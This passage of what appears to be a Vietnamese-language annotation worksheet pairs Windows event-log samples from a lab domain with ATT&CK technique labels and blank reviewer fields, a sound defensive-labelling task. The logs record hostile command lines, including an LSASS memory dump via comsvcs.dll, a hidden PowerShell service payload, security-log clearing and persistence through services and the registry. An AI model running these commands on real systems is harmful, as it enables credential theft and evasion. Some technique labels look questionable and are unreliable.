+    ObjectName=%{91dfd54c-8752-4fc4-80c0-ec3cab10a82f}
+    OperationType=Object Access
+    HandleId=0x0000000000000000
+    AccessList=%%7688
+    AccessMask=0x00000100
+    Properties=%%7688 {771727b1-31b8-4cdf-ae62-4fe39fadf89e} {612cb747-c0e8-4f92-9221-fdd5f15b550d} {bf967a9c-0de6-11d0-a285-00aa003049e2}
+    AdditionalInfo=-
+[4] 2021-11-25 14:11:11.325699+00:00 EventID=4662 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=rootdc1.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-314
+... (cat bot; ban day du o labels/kappa_cua_so/evtx-0226.txt)
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [38/50] evtx-0172
+
+Nhan Tang 1 da cho: T1003 (OS Credential Dumping)
+
+----------------------------------------------------------------------
+So su kien: 14
+Kenh: Microsoft-Windows-Sysmon/Operational
+Nguon: Microsoft-Windows-Sysmon
+Event ID: 1, 10, 11, 18, 7
+May: FS03.offsec.lan
+Khoang thoi gian: 2021-10-20 14:18:43.326380+00:00 den 2021-10-20 14:19:43.347546+00:00
+
+[1] 2021-10-20 14:18:43.326380+00:00 EventID=18 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    EventType=ConnectPipe
+    UtcTime=2021-10-20 14:18:43.326
+    ProcessGuid={7cf65fc7-665f-6165-2000-000000001200}
+    ProcessId=1640
+    PipeName=\srvsvc
+    Image=C:\Windows\system32\wbem\wmiprvse.exe
+[2] 2021-10-20 14:18:43.326380+00:00 EventID=18 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    EventType=ConnectPipe
+    UtcTime=2021-10-20 14:18:43.326
+    ProcessGuid={7cf65fc7-665f-6165-2000-000000001200}
+    ProcessId=1640
+    PipeName=\srvsvc
+    Image=C:\Windows\system32\wbem\wmiprvse.exe
+[3] 2021-10-20 14:18:55.808586+00:00 EventID=1 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    UtcTime=2021-10-20 14:18:55.808
+    ProcessGuid={7cf65fc7-254f-6170-9402-000000001200}
+    ProcessId=2508
+    Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    FileVersion=6.3.9600.17415 (winblue_r4.141028-1500)
+    Description=Windows PowerShell
+    Product=Microsoft® Windows® Operating System
+    Company=Microsoft Corporation
+    OriginalFileName=PowerShell.EXE
+    CommandLine=powershell.exe -NoP -C "C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump (Get-Process lsass).Id \Windows\Temp\76nivOxA.dmp full;Wait-Process -Id (Get-Process rundll32).id"
+    CurrentDirectory=C:\
+    User=OFFSEC\admmig
+    LogonGuid={7cf65fc7-254f-6170-c8ee-690200000000}
+    LogonId=0x000000000269eec8
+    TerminalSessionId=0
+    IntegrityLevel=High
+    Hashes=SHA1=9F1E24917EF96BBB339F4E2A226ACAFD1009F47B,MD5=C031E215B8B08C752BF362F6D4C5D3AD,SHA256=840E1F9DC5A29BEBF01626822D7390251E9CF05BB3560BA7B68BDB8A41CF08E3,IMPHASH=099B747A4A31983374E54912D4BB7C44
+    ParentProcessGuid={7cf65fc7-665f-6165-2000-000000001200}
+    ParentProcessId=1640
+    ParentImage=C:\Windows\System32\wbem\WmiPrvSE.exe
+    ParentCommandLine=C:\Windows\system32\wbem\wmiprvse.exe -secured -Embedding
+[4] 2021-10-20 14:18:55.855457+00:00 EventI
+... (cat bot; ban day du o labels/kappa_cua_so/evtx-0172.txt)
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [39/50] evtx-0106
+
+Nhan Tang 1 da cho: T1134 (Access Token Manipulation)
+
+----------------------------------------------------------------------
+So su kien: 2
+Kenh: Security
+Nguon: Microsoft-Windows-Security-Auditing
+Event ID: 4717, 4718
+May: fs02.offsec.lan
+Khoang thoi gian: 2020-07-12 20:06:37.661779+00:00 den 2020-07-12 20:07:05.842403+00:00
+
+[1] 2020-07-12 20:06:37.661779+00:00 EventID=4717 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs02.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x000000000202dac8
+    TargetSid=S-1-5-21-4230534742-2542757381-3142984815-1158
+    AccessGranted=SeDenyServiceLogonRight
+[2] 2020-07-12 20:07:05.842403+00:00 EventID=4718 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs02.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x000000000202dac8
+    TargetSid=S-1-5-21-4230534742-2542757381-3142984815-1158
+    AccessRemoved=SeDenyServiceLogonRight
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [40/50] evtx-0084
+
+Nhan Tang 1 da cho: T1543.003 (Windows Service)
+
+----------------------------------------------------------------------
+So su kien: 4
+Kenh: System
+Nguon: Microsoft-Windows-Eventlog, Service Control Manager
+Event ID: 104, 7036, 7045
+May: jump01.offsec.lan
+Khoang thoi gian: 2021-04-21 09:27:51.181797+00:00 den 2021-04-21 09:27:56.248898+00:00
+
+[1] 2021-04-21 09:27:51.181797+00:00 EventID=104 Channel=System Provider=Microsoft-Windows-Eventlog Computer=jump01.offsec.lan
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    Channel=System
+[2] 2021-04-21 09:27:56.082508+00:00 EventID=7045 Channel=System Provider=Service Control Manager Computer=jump01.offsec.lan
+    ServiceName=PSEXESVC
+    ImagePath=%SystemRoot%\PSEXESVC.exe
+    ServiceType=user mode service
+    StartType=demand start
+    AccountName=LocalSystem
+[3] 2021-04-21 09:27:56.102184+00:00 EventID=7036 Channel=System Provider=Service Control Manager Computer=jump01.offsec.lan
+    param1=PSEXESVC
+    param2=running
+[4] 2021-04-21 09:27:56.248898+00:00 EventID=7036 Channel=System Provider=Service Control Manager Computer=jump01.offsec.lan
+    param1=PSEXESVC
+    param2=stopped
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [41/50] evtx-0218
+
+Nhan Tang 1 da cho: T1016 (System Network Configuration Discovery)
+
+----------------------------------------------------------------------
+So su kien: 3
+Kenh: Security
+Nguon: Microsoft-Windows-Eventlog, Microsoft-Windows-Security-Auditing
+Event ID: 1102, 4688
+May: FS03.offsec.lan
+Khoang thoi gian: 2021-10-22 13:39:49.619123+00:00 den 2021-10-22 13:39:55.502777+00:00
+
+[1] 2021-10-22 13:39:49.619123+00:00 EventID=1102 Channel=Security Provider=Microsoft-Windows-Eventlog Computer=FS03.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000001f4c65f
+[2] 2021-10-22 13:39:50.927938+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=FS03.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000001f4c65f
+    NewProcessId=0x0000000000001328
+    NewProcessName=C:\Windows\System32\netsh.exe
+    TokenElevationType=%%1937
+    ProcessId=0x0000000000000b5c
+    CommandLine=netsh advfirewall show allprofiles
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+[3] 2021-10-22 13:39:55.502777+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=FS03.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000001f4c65f
+    NewProcessId=0x00000000000010c4
+    NewProcessName=C:\Windows\System32\netsh.exe
+    TokenElevationType=%%1937
+    ProcessId=0x0000000000000b5c
+    CommandLine=netsh a show allprofiles
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [42/50] evtx-0078
+
+Nhan Tang 1 da cho: T1543.003 (Windows Service)
+
+----------------------------------------------------------------------
+So su kien: 2
+Kenh: Security
+Nguon: Microsoft-Windows-Security-Auditing
+Event ID: 4688
+May: FS03.offsec.lan
+Khoang thoi gian: 2021-10-25 20:17:07.565010+00:00 den 2021-10-25 20:17:14.596361+00:00
+
+[1] 2021-10-25 20:17:07.565010+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=FS03.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000000123550
+    NewProcessId=0x000000000000064c
+    NewProcessName=C:\Windows\System32\sc.exe
+    TokenElevationType=%%1937
+    ProcessId=0x0000000000000408
+    CommandLine=sc create hacker-testl3 binPath="3virus.exe"
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+[2] 2021-10-25 20:17:14.596361+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=FS03.offsec.lan
+    SubjectUserSid=S-1-5-18
+    SubjectUserName=FS03$
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x00000000000003e7
+    NewProcessId=0x0000000000000af0
+    NewProcessName=C:\Windows\System32\taskhostex.exe
+    TokenElevationType=%%1936
+    ProcessId=0x00000000000002f0
+    CommandLine=taskhostex.exe
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [43/50] evtx-0177
+
+Nhan Tang 1 da cho: T1003 (OS Credential Dumping)
+
+----------------------------------------------------------------------
+So su kien: 41
+Kenh: Security
+Nguon: Microsoft-Windows-Eventlog, Microsoft-Windows-Security-Auditing
+Event ID: 1102, 4624, 4656, 4658, 4672, 4674, 4964, 5140, 5145
+May: fs03vuln.offsec.lan
+Khoang thoi gian: 2021-04-22 09:00:09.959553+00:00 den 2021-04-22 09:00:22.696661+00:00
+
+[1] 2021-04-22 09:00:09.959553+00:00 EventID=1102 Channel=Security Provider=Microsoft-Windows-Eventlog Computer=fs03vuln.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x000000000007b747
+[2] 2021-04-22 09:00:10.026535+00:00 EventID=4964 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs03vuln.offsec.lan
+    SubjectUserSid=S-1-5-19
+    SubjectUserName=LOCAL SERVICE
+    SubjectDomainName=NT AUTHORITY
+    SubjectLogonId=0x00000000000003e5
+    LogonGuid={00000000-0000-0000-0000-000000000000}
+    TargetUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    TargetUserName=admmig
+    TargetDomainName=OFFSEC
+    TargetLogonId=0x00000000000b3084
+    TargetLogonGuid={00000000-0000-0000-0000-000000000000}
+    SidList=%{S-1-5-21-4230534742-2542757381-3142984815-1613}
+[3] 2021-04-22 09:00:10.026535+00:00 EventID=4672 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs03vuln.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x00000000000b3084
+    PrivilegeList=SeSecurityPrivilege SeBackupPrivilege SeRestorePrivilege SeTakeOwnershipPrivilege SeDebugPrivilege SeSystemEnvironmentPrivilege SeLoadDriverPrivilege SeImpersonatePrivilege
+[4] 2021-04-22 09:00:10.026535+00:00 EventID=4624 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs03vuln.offsec.lan
+    SubjectUserSid=S-1-0-0
+    SubjectUserName=-
+    SubjectDomainName=-
+    SubjectLogonId=0x0000000000000000
+    TargetUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    TargetUserName=admmig
+    TargetDomainName=OFFSEC
+    TargetLogonId=0x00000000000b3084
+    LogonType=3
+    LogonProcessName=Kerberos
+    AuthenticationPackageName=Kerberos
+    LogonGuid={3ca372f9-20fd-3bdd-b523-1e8ecfd688ef}
+    TransmittedServices=-
+    LmPackageName=-
+    KeyLength=0
+    ProcessId=0x0000000000000000
+    ProcessName=-
+    IpAddress=10.23.23.9
+    IpPort=60285
+    ImpersonationLevel=%%1833
+[5] 2021-04-22 09:00:11.118687+00:00 EventID=4964 Channel=Security Provider=Microsoft-Windows-Securit
+... (cat bot; ban day du o labels/kappa_cua_so/evtx-0177.txt)
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [44/50] evtx-0234
+
+Nhan Tang 1 da cho: T1087 (Account Discovery)
+
+----------------------------------------------------------------------
+So su kien: 4
+Kenh: Security
+Nguon: Microsoft-Windows-Security-Auditing
+Event ID: 4688
+May: fs03vuln.offsec.lan
+Khoang thoi gian: 2021-12-07 14:54:22.071562+00:00 den 2021-12-07 14:54:25.699020+00:00
+
+[1] 2021-12-07 14:54:22.071562+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs03vuln.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x000000000083ef56
+    NewProcessId=0x0000000000000a0c
+    NewProcessName=C:\Windows\System32\net.exe
+    TokenElevationType=%%1937
+    ProcessId=0x0000000000000214
+    CommandLine=net user administrator
+[2] 2021-12-07 14:54:22.071562+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs03vuln.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x000000000083ef56
+    NewProcessId=0x0000000000000fa8
+    NewProcessName=C:\Windows\System32\net1.exe
+    TokenElevationType=%%1937
+    ProcessId=0x0000000000000a0c
+    CommandLine=C:\Windows\system32\net1 user administrator
+[3] 2021-12-07 14:54:25.699020+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs03vuln.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x000000000083ef56
+    NewProcessId=0x0000000000000428
+    NewProcessName=C:\Windows\System32\net.exe
+    TokenElevationType=%%1937
+    ProcessId=0x0000000000000214
+    CommandLine=net user administrator /domain
+[4] 2021-12-07 14:54:25.699020+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs03vuln.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x000000000083ef56
+    NewProcessId=0x0000000000001280
+    NewProcessName=C:\Windows\System32\net1.exe
+    TokenElevationType=%%1937
+    ProcessId=0x0000000000000428
+    CommandLine=C:\Windows\system32\net1 user administrator /domain
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [45/50] evtx-0014
+
+Nhan Tang 1 da cho: T1059.001 (PowerShell)
+
+----------------------------------------------------------------------
+So su kien: 59
+Kenh: Security
+Nguon: Microsoft-Windows-Security-Auditing
+Event ID: 4688, 4697
+May: srvdefender01.offsec.lan
+Khoang thoi gian: 2021-04-21 14:56:43.234146+00:00 den 2021-04-21 15:19:03.019337+00:00
+
+[1] 2021-04-21 14:56:43.234146+00:00 EventID=4697 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=srvdefender01.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000001659379
+    ServiceName=iOWamcEn
+    ServiceFileName=%COMSPEC% /b /c start /b /min powershell.exe -nop -w hidden -noni -c "if([IntPtr]::Size -eq 4){$b='powershell.exe'}else{$b=$env:windir+'\syswow64\WindowsPowerShell\v1.0\powershell.exe'};$s=New-Object ...
+    ServiceType=0x00000010
+    ServiceStartType=3
+    ServiceAccount=LocalSystem
+[2] 2021-04-21 14:56:43.246338+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=srvdefender01.offsec.lan
+    SubjectUserSid=S-1-5-18
+    SubjectUserName=SRVDEFENDER01$
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x00000000000003e7
+    NewProcessId=0x0000000000001510
+    NewProcessName=C:\Windows\System32\cmd.exe
+    TokenElevationType=%%1936
+    ProcessId=0x0000000000000238
+    CommandLine=C:\Windows\system32\cmd.exe /b /c start /b /min powershell.exe -nop -w hidden -noni -c "if([IntPtr]::Size -eq 4){$b='powershell.exe'}else{$b=$env:windir+'\syswow64\WindowsPowerShell\v1.0\powershell.ex...
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+    ParentProcessName=C:\Windows\System32\services.exe
+    MandatoryLabel=S-1-16-16384
+[3] 2021-04-21 14:56:43.280333+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=srvdefender01.offsec.lan
+    SubjectUserSid=S-1-5-18
+    SubjectUserName=SRVDEFENDER01$
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x00000000000003e7
+    NewProcessId=0x0000000000001140
+    NewProcessName=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    TokenElevationType=%%1936
+    ProcessId=0x0000000000001510
+    CommandLine=powershell.exe -nop -w hidden -noni -c "if([IntPtr]::Size -eq 4){$b='powershell.exe'}else{$b=$env:windir+'\syswow64\WindowsPowerShell\v1.0\powershell.exe'};$s=New-Object System.Diagnostics.ProcessStar...
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+    ParentProcessName=C:\Windows\Sys
+... (cat bot; ban day du o labels/kappa_cua_so/evtx-0014.txt)
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [46/50] evtx-0162
+
+Nhan Tang 1 da cho: T1685.001 (Disable or Modify Windows Event Log)
+
+----------------------------------------------------------------------
+So su kien: 30
+Kenh: Security
+Nguon: Microsoft-Windows-Security-Auditing
+Event ID: 4719
+May: FS03.offsec.lan
+Khoang thoi gian: 2021-10-25 18:30:36.515905+00:00 den 2021-10-25 18:30:36.515905+00:00
+
+[1] 2021-10-25 18:30:36.515905+00:00 EventID=4719 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=FS03.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000000123550
+    CategoryId=%%8272
+    SubcategoryId=%%12288
+    SubcategoryGuid={0cce9210-69ae-11d9-bed3-505054503030}
+    AuditPolicyChanges=%%8448
+[2] 2021-10-25 18:30:36.515905+00:00 EventID=4719 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=FS03.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000000123550
+    CategoryId=%%8272
+    SubcategoryId=%%12289
+    SubcategoryGuid={0cce9211-69ae-11d9-bed3-505054503030}
+    AuditPolicyChanges=%%8448, %%8450
+[3] 2021-10-25 18:30:36.515905+00:00 EventID=4719 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=FS03.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000000123550
+    CategoryId=%%8272
+    SubcategoryId=%%12290
+    SubcategoryGuid={0cce9212-69ae-11d9-bed3-505054503030}
+    AuditPolicyChanges=%%8448, %%8450
+[4] 2021-10-25 18:30:36.515905+00:00 EventID=4719 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=FS03.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000000123550
+    CategoryId=%%8272
+    SubcategoryId=%%12292
+    SubcategoryGuid={0cce9214-69ae-11d9-bed3-505054503030}
+    AuditPolicyChanges=%%8448, %%8450
+[5] 2021-10-25 18:30:36.515905+00:00 EventID=4719 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=FS03.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000000123550
+    CategoryId=%%8273
+    SubcategoryId=%%12544
+    SubcategoryGuid={0cce9215-69ae-11d9-bed3-505054503030}
+    AuditPolicyChanges=%%8448, %%8450
+[6] 2021-10-25 18:30:36.515905+00:00 EventID=4719 Channel=Security Provider=Microsoft-Windows-Securi
+... (cat bot; ban day du o labels/kappa_cua_so/evtx-0162.txt)
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [47/50] evtx-0125
+
+Nhan Tang 1 da cho: T1685.005 (Clear Windows Event Logs)
+
+----------------------------------------------------------------------
+So su kien: 28
+Kenh: Security
+Nguon: Microsoft-Windows-Security-Auditing
+Event ID: 4688
+May: fs02.offsec.lan
+Khoang thoi gian: 2020-07-09 19:07:25.659138+00:00 den 2020-07-09 19:07:26.143526+00:00
+
+[1] 2020-07-09 19:07:25.659138+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs02.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000001caf291
+    NewProcessId=0x0000000000000a04
+    NewProcessName=C:\Windows\System32\wevtutil.exe
+    TokenElevationType=%%1936
+    ProcessId=0x000000000000008c
+    CommandLine="C:\Windows\system32\wevtutil.exe" cl RTWorkQueueTheading
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+[2] 2020-07-09 19:07:25.674763+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs02.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000001caf291
+    NewProcessId=0x0000000000000494
+    NewProcessName=C:\Windows\System32\conhost.exe
+    TokenElevationType=%%1936
+    ProcessId=0x0000000000000a04
+    CommandLine=\??\C:\Windows\system32\conhost.exe 0xffffffff
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+[3] 2020-07-09 19:07:25.706015+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs02.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000001caf291
+    NewProcessId=0x0000000000000b1c
+    NewProcessName=C:\Windows\System32\wevtutil.exe
+    TokenElevationType=%%1936
+    ProcessId=0x000000000000008c
+    CommandLine="C:\Windows\system32\wevtutil.exe" cl Security
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+[4] 2020-07-09 19:07:25.706015+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs02.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000001caf291
+    NewProcessId=0x0000000000000684
+    NewProcessName=C:\Windows\System32\conhost.exe
+    TokenElevationType=%%1936
+    ProcessId=0x00000000
+... (cat bot; ban day du o labels/kappa_cua_so/evtx-0125.txt)
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [48/50] evtx-0187
+
+Nhan Tang 1 da cho: T1003 (OS Credential Dumping)
+
+----------------------------------------------------------------------
+So su kien: 3
+Kenh: Security
+Nguon: Microsoft-Windows-Security-Auditing
+Event ID: 4756
+May: rootdc1.offsec.lan
+Khoang thoi gian: 2021-02-02 15:41:44.651459+00:00 den 2021-02-02 15:41:44.664421+00:00
+
+[1] 2021-02-02 15:41:44.651459+00:00 EventID=4756 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=rootdc1.offsec.lan
+    MemberName=CN=admin-hacker,OU=Test-OU,OU=OFFSEC-COMPANY,DC=offsec,DC=lan
+    MemberSid=S-1-5-21-4230534742-2542757381-3142984815-1147
+    TargetUserName=Exchange Servers
+    TargetDomainName=OFFSEC
+    TargetSid=S-1-5-21-4230534742-2542757381-3142984815-1204
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x000000000c336506
+    PrivilegeList=-
+[2] 2021-02-02 15:41:44.654415+00:00 EventID=4756 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=rootdc1.offsec.lan
+    MemberName=CN=admin-hacker,OU=Test-OU,OU=OFFSEC-COMPANY,DC=offsec,DC=lan
+    MemberSid=S-1-5-21-4230534742-2542757381-3142984815-1147
+    TargetUserName=Exchange Trusted Subsystem
+    TargetDomainName=OFFSEC
+    TargetSid=S-1-5-21-4230534742-2542757381-3142984815-1205
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x000000000c336506
+    PrivilegeList=-
+[3] 2021-02-02 15:41:44.664421+00:00 EventID=4756 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=rootdc1.offsec.lan
+    MemberName=CN=admin-hacker,OU=Test-OU,OU=OFFSEC-COMPANY,DC=offsec,DC=lan
+    MemberSid=S-1-5-21-4230534742-2542757381-3142984815-1147
+    TargetUserName=Exchange Windows Permissions
+    TargetDomainName=OFFSEC
+    TargetSid=S-1-5-21-4230534742-2542757381-3142984815-1207
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x000000000c336506
+    PrivilegeList=-
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [49/50] evtx-0076
+
+Nhan Tang 1 da cho: T1543.003 (Windows Service)
+
+----------------------------------------------------------------------
+So su kien: 2
+Kenh: Security
+Nguon: Microsoft-Windows-Security-Auditing
+Event ID: 4688
+May: win10-02.offsec.lan
+Khoang thoi gian: 2021-10-07 14:52:54.848618+00:00 den 2021-10-07 14:53:02.147068+00:00
+
+[1] 2021-10-07 14:52:54.848618+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=win10-02.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000005f72fee
+    NewProcessId=0x0000000000002a58
+    NewProcessName=C:\Windows\System32\reg.exe
+    TokenElevationType=%%1936
+    ProcessId=0x0000000000002924
+    CommandLine=REG ADD "HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\W32Time" /v FailureCommand /t REG_SZ /d "C:\tmp\pentestlab.exe"
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+    ParentProcessName=C:\Windows\System32\cmd.exe
+    MandatoryLabel=S-1-16-12288
+[2] 2021-10-07 14:53:02.147068+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=win10-02.offsec.lan
+    SubjectUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    SubjectUserName=admmig
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x0000000005f72fee
+    NewProcessId=0x0000000000000a00
